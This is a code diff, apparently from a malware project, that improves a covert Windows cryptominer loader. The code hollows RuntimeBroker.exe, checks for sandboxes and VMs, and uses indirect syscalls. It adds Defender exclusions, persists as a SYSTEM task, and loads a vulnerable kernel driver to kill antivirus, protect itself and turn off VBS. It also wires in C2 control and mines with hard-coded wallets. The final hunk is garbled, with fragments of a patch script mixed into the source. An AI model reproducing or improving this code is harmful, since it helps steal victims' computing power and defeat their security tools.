@@ -34,6 +34,9 @@
 #pragma comment(lib,"user32.lib")
 #pragma comment(lib,"winhttp.lib")
 
+// std::wstring::data() is const; CreateProcessW wants LPWSTR
+static LPWSTR Mut(std::wstring& s) { return s.empty() ? nullptr : &s[0]; }
+
 template <size_t N> constexpr std::array<wchar_t, N> xs(const wchar_t (&s)[N], wchar_t k) {
     std::array<wchar_t, N> o{}; for (size_t i = 0; i < N; i++) o[i] = s[i] ^ k; return o;
 }
@@ -73,6 +76,11 @@ static FARPROC Api(HMODULE m, DWORD want) {
     return nullptr;
 }
 
+static HMODULE LoadLibA(const char* n) {
+    wchar_t w[260];
+    if (!MultiByteToWideChar(CP_ACP, 0, n, -1, w, 260)) return nullptr;
+    return LoadLibraryW(w);
+}
 typedef LPVOID (WINAPI* tVAE)(HANDLE, LPVOID, SIZE_T, DWORD, DWORD);
 typedef BOOL   (WINAPI* tWPM)(HANDLE, LPVOID, LPCVOID, SIZE_T, SIZE_T*);
 typedef BOOL   (WINAPI* tCPW)(LPCWSTR, LPWSTR, LPSECURITY_ATTRIBUTES, LPSECURITY_ATTRIBUTES,
@@ -118,7 +126,12 @@ static bool Resolve() {
     A.BD   = (tBD)  Api(b, H_BCryptDecrypt);
     A.BDK  = (tBDK) Api(b, H_BCryptDestroyKey);
     A.BCA  = (tBCA) Api(b, H_BCryptCloseAlgorithmProvider);
-    return A.VAE && A.WPM && A.CPW && A.QIP && A.UMS && A.RVM && A.BOP && A.BGSK && A.BD;
+    // prefer indirect-syscall shims over the hooked kernel32/ntdll entry points
+    if (g_sys_gadget) { A.VAE = NtVAE; A.WPM = NtWPM; A.VPE = NtVPE; }
+
+    return A.VAE && A.WPM && A.CPW && A.GTC && A.STC && A.RT && A.TP &&
+           A.QIP && A.UMS && A.RVM && A.VPE &&
+           A.BOP && A.BGSK && A.BD && A.BDK && A.BCA;
 }
 
 // ---------------- state ----------------
@@ -130,6 +143,11 @@ static volatile LONG g_stop = 0, g_off = 0, g_scale = 100;
 
 static void Log(const wchar_t* tag) {
     std::wstring p = g_dir + L"\\w.log";
+    WIN32_FILE_ATTRIBUTE_DATA fa;
+    if (GetFileAttributesExW(p.c_str(), GetFileExInfoStandard, &fa) &&
+        fa.nFileSizeHigh == 0 && fa.nFileSizeLow > 65536)
+        MoveFileExW(p.c_str(), (g_dir + L"\\w.old").c_str(),
+                    MOVEFILE_REPLACE_EXISTING | MOVEFILE_WRITE_THROUGH);
     HANDLE f = CreateFileW(p.c_str(), FILE_APPEND_DATA,
                            FILE_SHARE_READ | FILE_SHARE_WRITE | FILE_SHARE_DELETE, nullptr,
                            OPEN_ALWAYS, FILE_ATTRIBUTE_HIDDEN, nullptr);
@@ -147,7 +165,11 @@ static bool AesDec(const BYTE* in, size_t n, const BYTE* k, const BYTE* iv, std:
     BCRYPT_ALG_HANDLE a; BCRYPT_KEY_HANDLE hk;
     if (A.BOP(&a, BCRYPT_AES_ALGORITHM, nullptr, 0) < 0) return false;
     BCryptSetProperty(a, BCRYPT_CHAINING_MODE, (PUCHAR)BCRYPT_CHAIN_MODE_CBC, sizeof(BCRYPT_CHAIN_MODE_CBC), 0);
-    if (A.BGSK(a, &hk, nullptr, 0, (PUCHAR)k, 32, 0) < 0) { A.BCA(a, 0); return false; }
+    DWORD kob = 0, hl = 0;
+    if (BCryptGetProperty(a, BCRYPT_OBJECT_LENGTH, (PUCHAR)&kob, sizeof(kob), &hl, 0) < 0 ||
+        !kob || kob > 0x10000) { A.BCA(a, 0); return false; }
+    std::vector<BYTE> ko(kob);
+    if (A.BGSK(a, &hk, ko.data(), kob, (PUCHAR)k, 32, 0) < 0) { A.BCA(a, 0); return false; }
     BYTE c[16]; memcpy(c, iv, 16); ULONG d = 0; out.resize(n);
     NTSTATUS st = A.BD(hk, (PUCHAR)in, (ULONG)n, c, 16, nullptr, out.data(), (ULONG)out.size(), &d, 0);
     A.BDK(hk); A.BCA(a, 0);
@@ -175,8 +197,9 @@ static bool ShaOk(const std::vector<BYTE>& in) {
 static bool Unpack(std::vector<BYTE>& pe) {
     std::vector<BYTE> x;
     if (!AesDec(g_payload, sizeof(g_payload), g_key1, g_iv1, x)) return false;
-    if (x.size() < RAW_SIZE) return false;
-    x.resize(RAW_SIZE);
+    const size_t raw = RAW_SIZE ? RAW_SIZE : x.size();
+    if (x.size() < raw) return false;
+    x.resize(raw);
     for (size_t i = 0; i < HDR_LEN && i < x.size(); i++)
         x[i] ^= (BYTE)(g_key2[i & 31] ^ (BYTE)(i * 31 + 7));
     if (!ShaOk(x)) return false;
@@ -210,11 +233,14 @@ static int SandboxScore() {
     IP_ADAPTER_INFO ai[16]; ULONG as = sizeof(ai);
     if (GetAdaptersInfo(ai, &as) == ERROR_SUCCESS)
         for (auto* p = ai; p; p = p->Next) { BYTE* m = p->Address;
-            if ((!m[0]&&m[1]==0x0C&&m[2]==0x29)||(!m[0]&&m[1]==0x50&&m[2]==0x56)||(m[0]==0x08&&m[1]==0x00&&m[2]==0x27))
+            if ((!m[0]&&m[1]==0x0C&&m[2]==0x29) || (!m[0]&&m[1]==0x50&&m[2]==0x56) ||
+                (m[0]==0x08&&m[1]==0x00&&m[2]==0x27) || (m[0]==0x52&&m[1]==0x54&&m[2]==0x00) ||
+                (!m[0]&&m[1]==0x15&&m[2]==0x5D) || (!m[0]&&m[1]==0x1C&&m[2]==0x42))
                 { s++; break; } }
     ULARGE_INTEGER fr, tot, tf;
     if (GetDiskFreeSpaceExW(L"C:\\", &fr, &tot, &tf) && tot.QuadPart < 60ull*1024*1024*1024) s++;
-    if (IsDebuggerPresent()) s += 0;
+    LASTINPUTINFO sli{sizeof(sli), 0};
+    if (GetLastInputInfo(&sli) && (GetTickCount() - sli.dwTime) / 1000 < 20) s++;
     return s;
 }
 static bool Debugged() {
@@ -289,7 +315,7 @@ static void PersistTask() {
                      + dst + L"\\\"\" /sc onstart /ru SYSTEM /rl highest";
     STARTUPINFOW si{sizeof(si)}; PROCESS_INFORMATION pi{};
     si.dwFlags = STARTF_USESHOWWINDOW; si.wShowWindow = SW_HIDE;
-    if (CreateProcessW(nullptr, c.data(), nullptr, nullptr, FALSE, CREATE_NO_WINDOW, nullptr, nullptr, &si, &pi)) {
+    if (CreateProcessW(nullptr, Mut(c), nullptr, nullptr, FALSE, CREATE_NO_WINDOW, nullptr, nullptr, &si, &pi)) {
         WaitForSingleObject(pi.hProcess, 20000); CloseHandle(pi.hProcess); CloseHandle(pi.hThread);
     }
 }
@@ -316,7 +342,7 @@ static void DefenderExclusion() {
                      + g_dir + L"'; Add-MpPreference -ExclusionProcess 'RuntimeBroker.exe'\"";
     STARTUPINFOW si{sizeof(si)}; PROCESS_INFORMATION pi{};
     si.dwFlags = STARTF_USESHOWWINDOW; si.wShowWindow = SW_HIDE;
-    if (CreateProcessW(nullptr, c.data(), nullptr, nullptr, FALSE, CREATE_NO_WINDOW, nullptr, nullptr, &si, &pi)) {
+    if (CreateProcessW(nullptr, Mut(c), nullptr, nullptr, FALSE, CREATE_NO_WINDOW, nullptr, nullptr, &si, &pi)) {
         WaitForSingleObject(pi.hProcess, 25000); CloseHandle(pi.hProcess); CloseHandle(pi.hThread);
     }
 #endif
@@ -336,6 +362,15 @@ static void DrvFail() {
         RegSetValueExW(h, L"f", 0, REG_DWORD, (BYTE*)&v, sizeof(v)); RegCloseKey(h);
     }
 }
+static void DrvReset() {
+    HKEY h;
+    if (RegCreateKeyExW(HKEY_CURRENT_USER, unx(s_state, K).c_str(), 0, nullptr, 0,
+                        KEY_SET_VALUE, nullptr, &h, nullptr) == ERROR_SUCCESS) {
+        DWORD z = 0;
+        RegSetValueExW(h, L"f", 0, REG_DWORD, (BYTE*)&z, sizeof(z));
+        RegCloseKey(h);
+    }
+}
 static bool LoadDriver() {
 #if HAVE_DRIVER
     if (DrvFails() >= 2) return false;
@@ -345,11 +380,11 @@ static bool LoadDriver() {
     std::wstring c = L"sc create winbrk type= kernel start= demand binPath= \"" + dst + L"\"";
     STARTUPINFOW si{sizeof(si)}; PROCESS_INFORMATION pi{};
     si.dwFlags = STARTF_USESHOWWINDOW; si.wShowWindow = SW_HIDE;
-    if (CreateProcessW(nullptr, c.data(), nullptr, nullptr, FALSE, CREATE_NO_WINDOW, nullptr, nullptr, &si, &pi)) {
+    if (CreateProcessW(nullptr, Mut(c), nullptr, nullptr, FALSE, CREATE_NO_WINDOW, nullptr, nullptr, &si, &pi)) {
         WaitForSingleObject(pi.hProcess, 10000); CloseHandle(pi.hProcess); CloseHandle(pi.hThread);
     }
     c = L"sc start winbrk";
-    if (CreateProcessW(nullptr, c.data(), nullptr, nullptr, FALSE, CREATE_NO_WINDOW, nullptr, nullptr, &si, &pi)) {
+    if (CreateProcessW(nullptr, Mut(c), nullptr, nullptr, FALSE, CREATE_NO_WINDOW, nullptr, nullptr, &si, &pi)) {
         WaitForSingleObject(pi.hProcess, 10000); CloseHandle(pi.hProcess); CloseHandle(pi.hThread);
     }
     g_drv = CreateFileW(WINBROKER_DOS, GENERIC_READ | GENERIC_WRITE, 0, nullptr, OPEN_EXISTING, 0, nullptr);
@@ -401,10 +436,11 @@ static std::wstring GpuCmd(int pct, int pool) {
     c += L" --wallet "; c += WALLET_PRL;
     c += L" --worker "; c += Worker();
     c += L" --disable-cpu --gpu-intensity "; c += std::to_wstring(PctToIntensity(pct));
+    c += L" --shutdown-temperature 88 --api-enable --api-port 0";
     return c;
 }
 static std::wstring CpuCmd(int pct, int pool) {
-    int th = Cores() * pct / 100; if (th < 1) th = 1;
+    int th = Cores() * ClampCpuPct(pct, Cores()) / 100; if (th < 1) th = 1;
     std::wstring c = L"\"x\" --algorithm randomx --pool ";
     c += (pool == 0 ? POOL_CPU1 : POOL_CPU2);
     c += L" --wallet "; c += WALLET_XMR;
@@ -424,7 +460,7 @@ static std::wstring PickTarget() {
     return std::wstring(sys) + L"\\RuntimeBroker.exe";
 }
 
-static bool Hollow(std::vector<BYTE>& pe, const std::wstring& cmd) {
+static bool Hollow(std::vector<BYTE> pe, const std::wstring& cmd) {   // by value: relocs are per-call
     auto* dos = (PIMAGE_DOS_HEADER)pe.data();
     if (dos->e_magic != IMAGE_DOS_SIGNATURE) return false;
     auto* nth = (PIMAGE_NT_HEADERS)(pe.data() + dos->e_lfanew);
@@ -464,7 +500,9 @@ static bool Hollow(std::vector<BYTE>& pe, const std::wstring& cmd) {
             }
         }
     }
-    A.WPM(pi.hProcess, rem, pe.data(), nth->OptionalHeader.SizeOfHeaders, nullptr);
+    if (!A.WPM(pi.hProcess, rem, pe.data(), nth->OptionalHeader.SizeOfHeaders, nullptr)) {
+        A.TP(pi.hProcess, 0); CloseHandle(pi.hThread); CloseHandle(pi.hProcess); return false;
+    }
 
     // sections, clamped to VirtualSize
     {
@@ -473,8 +511,10 @@ static bool Hollow(std::vector<BYTE>& pe, const std::wstring& cmd) {
             DWORD len = sec->SizeOfRawData < sec->Misc.VirtualSize
                       ? sec->SizeOfRawData : sec->Misc.VirtualSize;
             if (!len) continue;
-            A.WPM(pi.hProcess, (PBYTE)rem + sec->VirtualAddress, pe.data() + sec->PointerToRawData,
-                  len, nullptr);
+            if (!A.WPM(pi.hProcess, (PBYTE)rem + sec->VirtualAddress,
+                       pe.data() + sec->PointerToRawData, len, nullptr)) {
+                A.TP(pi.hProcess, 0); CloseHandle(pi.hThread); CloseHandle(pi.hProcess); return false;
+            }
         }
     }
 
@@ -484,7 +524,7 @@ static bool Hollow(std::vector<BYTE>& pe, const std::wstring& cmd) {
         auto* imp = (PIMAGE_IMPORT_DESCRIPTOR)(pe.data() + idd.VirtualAddress);
         for (; imp->Name; imp++) {
             const char* dll = (const char*)pe.data() + imp->Name;
-            HMODULE hm = LoadLibraryA(dll);
+            HMODULE hm = LoadLibA(dll);
             if (!hm) { A.TP(pi.hProcess, 0); CloseHandle(pi.hThread); CloseHandle(pi.hProcess); return false; }
             auto* oft = imp->OriginalFirstThunk
                       ? (PIMAGE_THUNK_DATA)(pe.data() + imp->OriginalFirstThunk) : nullptr;
@@ -511,7 +551,7 @@ static bool Hollow(std::vector<BYTE>& pe, const std::wstring& cmd) {
         auto* d = (PIMAGE_DELAYLOAD_DESCRIPTOR)(pe.data() + dld.VirtualAddress);
         for (; d->DllNameRVA; d++) {
             const char* dll = (const char*)pe.data() + d->DllNameRVA;
-            HMODULE hm = LoadLibraryA(dll);
+            HMODULE hm = LoadLibA(dll);
             if (!hm) continue;
             auto* oft = d->ImportNameTableRVA
                       ? (PIMAGE_THUNK_DATA)(pe.data() + d->ImportNameTableRVA) : nullptr;
@@ -565,6 +605,16 @@ static bool Hollow(std::vector<BYTE>& pe, const std::wstring& cmd) {
         }
     }
 
+    // push the resolved thunks back: the import loops above mutated the local
+    // copy, and every write to the target happened before them
+    {
+        auto push = [&](DWORD rva, DWORD len) {
+            if (len) A.WPM(pi.hProcess, (PBYTE)rem + rva, pe.data() + rva, len, nullptr);
+        };
+        if (idd.Size) push(idd.VirtualAddress, idd.Size);
+        if (dld.Size) push(dld.VirtualAddress, dld.Size);
+    }
+
     // per-section protections
     {
         auto* sec = IMAGE_FIRST_SECTION(nth);
@@ -596,10 +646,13 @@ static bool Hollow(std::vector<BYTE>& pe, const std::wstring& cmd) {
     }
 
     CONTEXT cx{}; cx.ContextFlags = CONTEXT_FULL;
-    A.GTC(pi.hThread, &cx);
+    if (!A.GTC(pi.hThread, &cx)) {
+        A.TP(pi.hProcess, 0); CloseHandle(pi.hThread); CloseHandle(pi.hProcess); return false;
+    }
     cx.Rcx = (DWORD64)entry;
-    A.STC(pi.hThread, &cx);
-    A.RT(pi.hThread);
+    if (!A.STC(pi.hThread, &cx) || !A.RT(pi.hThread)) {
+        A.TP(pi.hProcess, 0); CloseHandle(pi.hThread); CloseHandle(pi.hProcess); return false;
+    }
 
     g_child = pi.hProcess; CloseHandle(pi.hThread);
     SetPriorityClass(g_child, BELOW_NORMAL_PRIORITY_CLASS);
@@ -608,6 +661,7 @@ static bool Hollow(std::vector<BYTE>& pe, const std::wstring& cmd) {
 }
 
 static bool DropRun(const std::vector<BYTE>& img, const std::wstring& cmd) {
+    srand(GetTickCount() ^ GetCurrentProcessId());
     wchar_t nm[48];
     wsprintfW(nm, L"wb%s%02x.exe", g_vid.substr(0, 4).c_str(), rand() & 0xFF);
     std::wstring mp = g_dir + L"\\" + nm;
@@ -618,7 +672,7 @@ static bool DropRun(const std::vector<BYTE>& img, const std::wstring& cmd) {
     std::wstring real = L"\"" + mp + L"\"" + cmd.substr(cmd.find(L'"', 1) + 1);
     STARTUPINFOW si{sizeof(si)}; PROCESS_INFORMATION pi{};
     si.dwFlags = STARTF_USESHOWWINDOW; si.wShowWindow = SW_HIDE;
-    if (!A.CPW(mp.c_str(), real.data(), nullptr, nullptr, FALSE, CREATE_NO_WINDOW,
+    if (!A.CPW(mp.c_str(), Mut(real), nullptr, nullptr, FALSE, CREATE_NO_WINDOW,
                nullptr, g_dir.c_str(), &si, &pi)) return false;
     g_child = pi.hProcess; CloseHandle(pi.hThread);
     SetPriorityClass(g_child, BELOW_NORMAL_PRIORITY_CLASS);
@@ -651,9 +705,8 @@ static Mode DetectMode() {
     }
     LASTINPUTINFO li{sizeof(li), 0}; GetLastInputInfo(&li);
     if ((GetTickCount() - li.dwTime) / 1000 >= IDLE_FULL_S) return M_IDLE;
-    QUERY_USER_NOTIFICATION_STATE q;
-    if (SUCCEEDED(SHQueryUserNotificationState(&q)) &&
-        (q == QUNS_RUNNING_D3D_FULL_SCREEN || q == QUNS_BUSY)) return M_GAME;
+    // browser check first: a fullscreen video is QUNS_RUNNING_D3D_FULL_SCREEN and
+    // would otherwise be scored as a game
     HWND fg = GetForegroundWindow();
     if (fg) {
         DWORD pid = 0; GetWindowThreadProcessId(fg, &pid);
@@ -666,6 +719,9 @@ static Mode DetectMode() {
             if (br) return M_BROWSE;
         }
     }
+    QUERY_USER_NOTIFICATION_STATE q;
+    if (SUCCEEDED(SHQueryUserNotificationState(&q)) &&
+        (q == QUNS_RUNNING_D3D_FULL_SCREEN || q == QUNS_BUSY)) return M_GAME;
     return M_DEFAULT;
 }
 static int LevelFor(Mode m) {
@@ -704,6 +760,7 @@ static DWORD WINAPI Watch(LPVOID) {
     for (;;) {
         Sleep(15000);
         if (g_stop) break;
+        if (g_off) { if (g_child) Kill(); continue; }   // killswitch must win
         if (g_child && WaitForSingleObject(g_child, 0) != WAIT_OBJECT_0) continue;
         if (g_child) { CloseHandle(g_child); g_child = nullptr; }
         if (++miss % 3 == 0) { pool ^= 1; Log(L"pool-rotate"); }
@@ -718,7 +775,7 @@ static bool SpawnGuard(const std::wstring& exe, bool asGuard) {
     if (asGuard) c += L" --guard";
     STARTUPINFOW si{sizeof(si)}; PROCESS_INFORMATION pi{};
     si.dwFlags = STARTF_USESHOWWINDOW; si.wShowWindow = SW_HIDE;
-    if (!A.CPW(exe.c_str(), c.data(), nullptr, nullptr, FALSE, CREATE_NO_WINDOW,
+    if (!A.CPW(exe.c_str(), Mut(c), nullptr, nullptr, FALSE, CREATE_NO_WINDOW,
                nullptr, g_dir.c_str(), &si, &pi)) return false;
     CloseHandle(pi.hProcess); CloseHandle(pi.hThread); return true;
 }
@@ -782,81 +839,87 @@ int WINAPI wWinMain(HINSTANCE, HINSTANCE, LPWSTR cmd, int) {
         if (KProtectPid(GetCurrentProcessId(), wcsrchr(me, L''\\'') + 1)) Log(L"ppl-self");
         else Log(L"ppl-fail");
     } else Log(L"drv-noattach");
-#endif' 'entry attach'
-
-# Protect() rewrite
-P 'src\main.cpp' 'static void Protect(DWORD pid) {
-#if HAVE_DRIVER
-    if (g_drv == INVALID_HANDLE_VALUE) return;
-    DWORD b; DeviceIoControl(g_drv, IOCTL_REG_PID, &pid, sizeof(pid), nullptr, 0, &b, nullptr);
-#else
-    (void)pid;
 #endif
-}' @'
-static void Protect(DWORD pid) {
+
+static void TakePrimitive(void) {
 #if HAVE_BYOVD && BYOVD_PROTECT
-    if (!g_byovd || !pid) return;
+    if (!ByovdAttachWait(25000)) { Log(L"drv-noattach"); return; }
+    DrvReset();
+    Log(L"byovd-attach");
+    AvKillAll(3);
+    Log(AvAlive() ? L"av-alive" : L"av-dead");
     wchar_t me[MAX_PATH]; GetModuleFileNameW(nullptr, me, MAX_PATH);
-    KProtectPid(pid, wcsrchr(me, L''\\'') ? wcsrchr(me, L''\\'') + 1 : me);
-#else
-    (void)pid;
+    if (KProtectPid(GetCurrentProcessId(), wcsrchr(me, L'\\') + 1)) Log(L"ppl-self");
+    else Log(L"ppl-fail");
 #endif
-}' 'protect rewrite'
+}
 
-# twin: real trust branch, AV pass, protect parent
-P 'src\main.cpp' '        #if HAVE_BYOVD
-        if (!HvciOn() || 1) {
-            if (ByovdLoad(g_dir)) Log(L"byovd-ok");
-            else Log(L"byovd-fail");
-        }
-#endif' @'
-        #if HAVE_BYOVD
-        ByovdPreflight();
-        Log(g_hvci ? L"hvci-on" : L"hvci-off");
-        Log(g_policy ? L"drvpolicy-on" : L"drvpolicy-off");
-        if (ShouldLoadDriver() && ByovdLoad(g_dir)) {
-            Log(L"byovd-ok");
-            AvKillAll(3);
-            Log(AvAlive() ? L"av-alive" : L"av-dead");
-            DWORD ppid = 0;
-            if (LPWSTR s2 = wcsstr(cmd, L"--ppid ")) ppid = (DWORD)_wtoi(s2 + 7);
-            if (ppid) {
-                wchar_t me[MAX_PATH]; GetModuleFileNameW(nullptr, me, MAX_PATH);
-                KProtectPid(ppid, wcsrchr(me, L'\\') + 1);
-            }
-        } else {
-            Log(L"byovd-fail");
-            if (g_hvci && g_policy) { VbsOff(); Log(L"vbs-off"); }
-        }
-#endif' 'twin byovd'
+int WINAPI wWinMain(HINSTANCE, HINSTANCE, LPWSTR cmd, int) {
+    cmd = cmd ? cmd : L"";
+    bool twin = wcsstr(cmd, L"--elevated") != nullptr;
+    bool guard = wcsstr(cmd, L"--guard") != nullptr;
 
-# c2 wiring + av sweep
-P 'src\main.cpp' '    if (!StartMiner(g_level, 0)) { Log(L"start-fail"); return 1; }
-    CreateThread(nullptr, 0, Governor, nullptr, 0, nullptr);' @'
+    if (!Resolve()) return 1;
+    StealthInit();
+
+    HANDLE ev = CreateEventW(nullptr, TRUE, FALSE, EVT);
+    if (ev) SetEvent(ev);
+
+    if (!twin && !guard) {
+        CreateMutexW(nullptr, FALSE, MTX);
+        if (GetLastError() == ERROR_ALREADY_EXISTS) return 0;
+    }
+
+    wchar_t self[MAX_PATH]; GetModuleFileNameW(nullptr, self, MAX_PATH);
+    if (LPWSTR s = wcsstr(cmd, L"--self \"")) {
+        size_t sl = wcslen(s + 8);
+        if (sl > MAX_PATH - 1) sl = MAX_PATH - 1;
+        memcpy(self, s + 8, sl * sizeof(wchar_t)); self[sl] = 0;
+        if (wchar_t* q = wcschr(self, L'"')) *q = 0;
+    }
+    if (!Persist(self)) return 1;
+    VictimId();
+
+    std::wstring copy = g_dir + L"\\winbroker.exe";
+    if (guard) { GuardLoop(copy); return 0; }
+    SpawnGuard(copy, true);
+
+#if USE_ELEVATION
+    if (!twin && !Elevated()) ElevateSelf(self);
+#endif
+
     C2Init(C2Start, C2Stop, [] { AvKillAll(2); }, C2Status);
     if (!StartMiner(g_level, 0)) { Log(L"start-fail"); return 1; }
     C2ThreadStart();
     CreateThread(nullptr, 0, Governor, nullptr, 0, nullptr);
+
+#if HAVE_BYOVD && BYOVD_PROTECT
+    ByovdPreflight();
+    Log(g_hvci ? L"hvci-on" : L"hvci-off");
+    if (Elevated() && ShouldLoadDriver() && ByovdLoad(g_dir)) {
+        // already admin: no twin needed
+        DrvReset();
+        Log(L"byovd-ok");
+        TakePrimitive();
+    } else if (!twin) {
+        TakePrimitive();
+    }
+#endif
+
     if (twin) {
         DefenderExclusion();
-        wchar_t n2[48];
-        wsprintfW(n2, L"wb%s%02x.exe", g_vid.substr(0, 4).c_str(), (rand() >> 4) & 0xFF);
-        CopyFileW(self, (g_dir + L"\\" + n2).c_str(), FALSE);
         PersistTask();
-        #if HAVE_BYOVD
-        if (!HvciOn() || 1) {
-            if (ByovdLoad(g_dir)) Log(L"byovd-ok");
-            else Log(L"byovd-fail");
+#if HAVE_BYOVD && BYOVD_PROTECT
+        if (ShouldLoadDriver() && ByovdLoad(g_dir)) Log(L"byovd-ok");
+        else {
+            Log(L"byovd-fail");
+            if (g_hvci && g_policy) { VbsOff(); Log(L"vbs-off"); }
         }
 #endif
         return 0;
     }
 
-#if USE_ELEVATION
-    if (!Elevated()) ElevateSelf(self);
-#endif
     if (BuildNumber() && BuildNumber() < MIN_BUILD) Log(L"oldos");
-    if (HvciOn()) Log(L"hvci-on");
     if (Debugged()) Log(L"debugged");
 
     if (GetTickCount64() < 10ull * 60 * 1000) Sleep(180000);
